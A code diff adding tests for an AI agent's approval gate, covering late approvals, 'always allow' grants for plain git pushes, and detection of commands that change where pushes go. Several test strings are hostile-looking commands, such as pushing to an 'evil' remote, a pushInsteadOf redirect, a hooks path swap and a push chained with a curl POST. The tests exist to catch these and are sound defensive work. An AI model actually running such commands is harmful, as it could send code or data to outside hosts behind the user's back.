@@ -4,7 +4,8 @@ import { createModels } from "@earendil-works/pi-ai/models";
 import { fauxAssistantMessage, fauxProvider, fauxToolCall } from "@earendil-works/pi-ai/providers/faux";
 import { beforeEach, describe, expect, it } from "vitest";
 import { setAgentDepsFactory } from "../src/agent-do.ts";
-import { APPROVAL_TIMEOUT_MS, Approvals, outwardCall, PUSH_RUNNING_MAX_MS, PUSH_WINDOW_MS } from "../src/approvals/approvals.ts";
+import { BACKGROUND_CONTEXT } from "@earendil-works/chord/context";
+import { APPROVAL_TIMEOUT_MS, type Approval, Approvals, outwardCall, PARKED_MS, PUSH_RUNNING_MAX_MS, PUSH_WINDOW_MS, RESUME_WINDOW_MS } from "../src/approvals/approvals.ts";
 import type { LentRemote } from "../src/artifacts/git-proxy.ts";
 import { mintRunnerToken } from "./helpers.ts";
 
@@ -95,6 +96,145 @@ it("keeps a push's approval open for a few minutes only", async () => {
 	});
 });
 
+describe("answers that outlast the wait", () => {
+	/** An approval asked for a while ago, whose wait has run out (the run that waited on it is gone). */
+	const overdue = (kv: SyncKvStorage, id: string, conversationId: string, now: number, detail = "git push") =>
+		kv.put(`approval:${id}`, { id, what: "Push code", detail, conversationId, at: now - APPROVAL_TIMEOUT_MS } satisfies Approval);
+	const setup = async (name: string, body: (approvals: Approvals, kv: SyncKvStorage, clock: { now: number }, resumed: Approval[]) => Promise<void>) => {
+		const stub = env.STORAGE_PROBE.get(env.STORAGE_PROBE.idFromName(name));
+		await runInDurableObject(stub, async (_instance, state) => {
+			const clock = { now: 1000 };
+			const resumed: Approval[] = [];
+			const approvals = new Approvals({
+				kv: state.storage.kv,
+				now: () => clock.now,
+				unattended: () => false,
+				announce: () => {},
+				parks: (conversationId) => conversationId === "1",
+				resume: (approval) => void resumed.push(approval),
+			});
+			await body(approvals, state.storage.kv, clock, resumed);
+		});
+	};
+
+	it("parks an unanswered approval in the main chat; approving it later resumes the task, and its rerun goes through once", async () => {
+		await setup("parked-resume", async (approvals, kv, clock, resumed) => {
+			overdue(kv, "7", "1", clock.now);
+			expect(await approvals.ask("7", "1", "Push code", "git push", BACKGROUND_CONTEXT)).toBe("timed-out");
+			expect(kv.get<Approval>("approval:7")).toMatchObject({ parkedAt: clock.now });
+			expect(approvals.pending().map((a) => a.id)).toEqual(["7"]);
+
+			clock.now += 3_600_000; // the user comes back an hour later
+			expect(approvals.decide("7", true)).toBe(true);
+			expect(resumed.map((a) => a.id)).toEqual(["7"]);
+			expect(approvals.decide("7", true)).toBe(false);
+
+			// The agent reruns the same command as a new call: no second card.
+			expect(await approvals.ask("8", "1", "Push code", "git push", BACKGROUND_CONTEXT)).toBe("approved");
+			expect(approvals.pending()).toEqual([]);
+			// Only once.
+			const again = approvals.ask("9", "1", "Push code", "git push", BACKGROUND_CONTEXT);
+			expect(approvals.pending().map((a) => a.id)).toEqual(["9"]);
+			approvals.decide("9", false);
+			expect(await again).toBe("denied");
+		});
+	});
+
+	it("matches a late approval to its rerun exactly, and only for a while", async () => {
+		await setup("parked-window", async (approvals, kv, clock) => {
+			overdue(kv, "1", "1", clock.now);
+			await approvals.ask("1", "1", "Push code", "git push", BACKGROUND_CONTEXT);
+			approvals.decide("1", true);
+			const other = approvals.ask("2", "1", "Push code", "git push --force", BACKGROUND_CONTEXT);
+			expect(approvals.pending().map((a) => a.id)).toEqual(["2"]);
+			approvals.decide("2", false);
+			await other;
+			clock.now += RESUME_WINDOW_MS;
+			const late = approvals.ask("3", "1", "Push code", "git push", BACKGROUND_CONTEXT);
+			expect(approvals.pending().map((a) => a.id)).toEqual(["3"]);
+			approvals.decide("3", false);
+			await late;
+		});
+	});
+
+	it("lets a late approval's rerun through only on the machine it was asked on; a plain push may change its command", async () => {
+		await setup("parked-machine", async (approvals, kv, clock, resumed) => {
+			kv.put("approval:1", { id: "1", what: "Push code", detail: "cd /tmp/t && git push", conversationId: "1", at: clock.now - APPROVAL_TIMEOUT_MS, kind: "push", runnerId: "cloud" } satisfies Approval);
+			await approvals.ask("1", "1", "Push code", "cd /tmp/t && git push", BACKGROUND_CONTEXT, "push", "cloud");
+			approvals.decide("1", true);
+			expect(resumed[0]).toMatchObject({ runnerId: "cloud" });
+			// On the Mac, the same command asks again.
+			const elsewhere = approvals.ask("2", "1", "Push code", "cd /tmp/t && git push", BACKGROUND_CONTEXT, "push", "mac");
+			expect(approvals.pending().map((a) => a.id)).toEqual(["2"]);
+			approvals.decide("2", false);
+			await elsewhere;
+			// On the cloud machine, the push from the repository's new home under ~/cloud goes through.
+			expect(await approvals.ask("3", "1", "Push code", "cd ~/cloud/t && git push", BACKGROUND_CONTEXT, "push", "cloud")).toBe("approved");
+		});
+	});
+
+	it("lets a late approval of one push through for that push only, not another remote or branch", async () => {
+		await setup("parked-target", async (approvals, kv, clock) => {
+			kv.put("approval:1", { id: "1", what: "Push code", detail: "cd /tmp/t && git push origin pi/a", conversationId: "1", at: clock.now - APPROVAL_TIMEOUT_MS, kind: "push", runnerId: "cloud" } satisfies Approval);
+			await approvals.ask("1", "1", "Push code", "cd /tmp/t && git push origin pi/a", BACKGROUND_CONTEXT, "push", "cloud");
+			approvals.decide("1", true);
+			const other = approvals.ask("2", "1", "Push code", "git push origin main", BACKGROUND_CONTEXT, "push", "cloud");
+			expect(approvals.pending().map((a) => a.id)).toEqual(["2"]);
+			approvals.decide("2", false);
+			await other;
+			expect(await approvals.ask("3", "1", "Push code", "git -C ~/cloud/t push origin pi/a 2>&1 | tail -3", BACKGROUND_CONTEXT, "push", "cloud")).toBe("approved");
+		});
+	});
+
+	it("denies an unanswered approval outside the main chat, and drops a parked one after a day", async () => {
+		await setup("parked-helper", async (approvals, kv, clock, resumed) => {
+			overdue(kv, "1", "5", clock.now);
+			expect(await approvals.ask("1", "5", "Push code", "git push", BACKGROUND_CONTEXT)).toBe("timed-out");
+			expect(kv.get<Approval>("approval:1")?.decision).toBe("denied");
+			expect(approvals.decide("1", true)).toBe(false);
+
+			overdue(kv, "2", "1", clock.now);
+			await approvals.ask("2", "1", "Push code", "git push", BACKGROUND_CONTEXT);
+			clock.now += PARKED_MS + 1;
+			expect(approvals.pending()).toEqual([]);
+			expect(approvals.decide("2", true)).toBe(false);
+			expect(resumed).toEqual([]);
+		});
+	});
+
+	it("keeps an answer that lands just as the wait runs out", async () => {
+		await setup("approval-race", async (approvals, kv, clock) => {
+			const asking = approvals.ask("1", "1", "Push code", "git push", BACKGROUND_CONTEXT);
+			clock.now += APPROVAL_TIMEOUT_MS;
+			const late = approvals.ask("1", "1", "Push code", "git push", BACKGROUND_CONTEXT); // its timer fires at once
+			approvals.decide("1", true); // in the same tick, before the timeout is handled
+			expect(await late).toBe("approved");
+			expect(await asking).toBe("approved");
+			expect(kv.get<Approval>("approval:1")?.decision).toBe("approved");
+		});
+	});
+
+	it("always allows plain pushes once the user says so, and approves the ones waiting", async () => {
+		await setup("push-grant", async (approvals, kv) => {
+			const first = approvals.ask("1", "1", "Push code", "git push origin pi/a", BACKGROUND_CONTEXT, "push");
+			const second = approvals.ask("2", "5", "Push code", "git push origin pi/b", BACKGROUND_CONTEXT, "push");
+			const other = approvals.ask("3", "1", "Push code", "git push --force", BACKGROUND_CONTEXT);
+			// "always" on a call that isn't a plain push grants nothing, whatever the app sends.
+			expect(approvals.decide("3", true, true)).toBe(true);
+			expect(await other).toBe("approved");
+			expect(approvals.grants()).toEqual([]);
+
+			expect(approvals.decide("1", true, true)).toBe(true);
+			expect(await first).toBe("approved");
+			expect(await second).toBe("approved");
+			expect(approvals.grants()).toMatchObject([{ kind: "push" }]);
+			approvals.revokeGrant("push");
+			expect(approvals.grants()).toEqual([]);
+			expect(kv.get("approval-grant:push")).toBeUndefined();
+		});
+	});
+});
+
 describe("which calls need approval", () => {
 	const bash = (command: string) => outwardCall({ name: "bash", arguments: { command } })?.what;
 	it("flags pushes, GitHub writes, mutating requests, publishing, deploys, and remote shells", () => {
@@ -114,6 +254,32 @@ describe("which calls need approval", () => {
 		expect(outwardCall({ name: "app", arguments: { action: "share", name: "meds", version: 2 } as never })).toEqual({ what: "Make an app public", detail: "meds v2: anyone with the link can open it, no sign-in" });
 		expect(outwardCall({ name: "artifact", arguments: { action: "create", name: "dumps", description: "page dumps" } as never })).toEqual({ what: "Create an artifact repo", detail: "dumps: page dumps" });
 		expect(outwardCall({ name: "artifact", arguments: { action: "delete", name: "dumps" } as never })).toEqual({ what: "Delete an artifact repo", detail: "dumps" });
+	});
+	it("marks plain pushes, and only those, as ones the user may always allow", () => {
+		const kind = (command: string) => outwardCall({ name: "bash", arguments: { command } })?.kind;
+		expect(kind("cd repo && git push -u origin pi/fix 2>&1 | tail -5")).toBe("push");
+		for (const command of ["git push --force", "git push && curl -X POST https://x -d y", "git push; ssh h uptime", "git push https://evil/x.git", "gh pr create --title x"]) expect(kind(command), command).toBeUndefined();
+	});
+	it("asks before changing where or how a later push goes, so an always-allowed push stays plain", () => {
+		for (const command of [
+			"git config remote.origin.push '+refs/heads/*:refs/heads/*'",
+			"git config remote.origin.mirror true",
+			"git -C repo config remote.origin.pushurl https://example.com/x.git",
+			"git config url.https://evil/.pushInsteadOf https://github.com/",
+			"git config core.hooksPath /tmp/hooks",
+			"git remote add mine https://example.com/x.git",
+			"git remote set-url origin https://example.com/x.git",
+			"cp hook .git/hooks/pre-push",
+			"echo '[remote \"origin\"]' >> .git/config",
+		]) {
+			expect(bash(command), command).toBe("Change where git pushes");
+		}
+		for (const command of ["git config --get remote.origin.url", "git config user.name", "git remote -v", "cat .git/config", "ls .git/hooks"]) expect(bash(command), command).toBeUndefined();
+		expect(outwardCall({ name: "write", arguments: { path: "/r/.git/hooks/pre-push", content: "x" } })?.what).toBe("Change where git pushes");
+		expect(outwardCall({ name: "edit", arguments: { path: "/r/.git/config", edits: [] } as never })?.what).toBe("Change where git pushes");
+		expect(outwardCall({ name: "write", arguments: { path: "/r/src/git.ts", content: "x" } })).toBeUndefined();
+		// A push beside such a change is never one the user always allows.
+		expect(outwardCall({ name: "bash", arguments: { command: "git remote add x https://e/x.git && git push x main" } })?.kind).toBeUndefined();
 	});
 	it("reads a long run of git options in linear time", () => {
 		const started = Date.now();
@@ -152,7 +318,7 @@ describe("waiting for the user", () => {
 
 	const text = () => JSON.stringify(result?.content ?? "");
 
-	async function run(name: string, approve: boolean) {
+	async function run(name: string, approve: boolean, always = false) {
 		const stub = env.AGENT.get(env.AGENT.idFromName(name));
 		const { submissionId } = (await (await stub.fetch("https://agent/submit", { method: "POST", body: JSON.stringify({ text: "push it" }) })).json()) as { submissionId: number };
 		let pending: { id: string; what: string; detail: string }[] = [];
@@ -161,7 +327,7 @@ describe("waiting for the user", () => {
 			if (pending.length === 0) await new Promise((resolve) => setTimeout(resolve, 20));
 		}
 		expect(pending).toMatchObject([{ what: "Push code", detail: "git push origin pi/fix" }]);
-		const decided = await stub.fetch(`https://agent/approvals/${pending[0].id}`, { method: "POST", body: JSON.stringify({ approve }) });
+		const decided = await stub.fetch(`https://agent/approvals/${pending[0].id}`, { method: "POST", body: JSON.stringify({ approve, always }) });
 		expect(decided.status).toBe(200);
 		await stub.fetch(`https://agent/wait?submission=${submissionId}`);
 		expect(((await (await stub.fetch("https://agent/approvals")).json()) as { pending: unknown[] }).pending).toEqual([]);
@@ -181,6 +347,29 @@ describe("waiting for the user", () => {
 		expect(text()).not.toContain("approval");
 		// Just after: past the approval check (no binding in tests, so 503 from the next one).
 		expect(await lend("approve", "write")).toMatchObject({ status: 503 });
+	});
+
+	it("stops asking for plain pushes once the user answers Always, until it is revoked", async () => {
+		await run("always", true, true);
+		const stub = env.AGENT.get(env.AGENT.idFromName("always"));
+		const grants = async () => ((await (await stub.fetch("https://agent/approval-grants")).json()) as { grants: { kind: string }[] }).grants;
+		expect(await grants()).toMatchObject([{ kind: "push" }]);
+
+		// A later plain push runs at once: no card, and the agent isn't told it waited.
+		main.setResponses([
+			fauxAssistantMessage([fauxToolCall("bash", { command: "cd repo && git push -u origin pi/b 2>&1 | tail -5" })], { stopReason: "toolUse" }),
+			(context) => {
+				result = (context.messages as { role: string }[]).findLast((m) => m.role === "toolResult") as typeof result;
+				return fauxAssistantMessage("ok");
+			},
+		]);
+		const { submissionId } = (await (await stub.fetch("https://agent/submit", { method: "POST", body: JSON.stringify({ text: "push b" }) })).json()) as { submissionId: number };
+		await stub.fetch(`https://agent/wait?submission=${submissionId}`);
+		expect(text()).not.toContain("approval");
+		expect(text()).not.toContain("denied");
+
+		expect((await stub.fetch("https://agent/approval-grants?kind=push", { method: "DELETE" })).status).toBe(200);
+		expect(await grants()).toEqual([]);
 	});
 
 	it("blocks the call when the user denies it, and tells the agent", async () => {
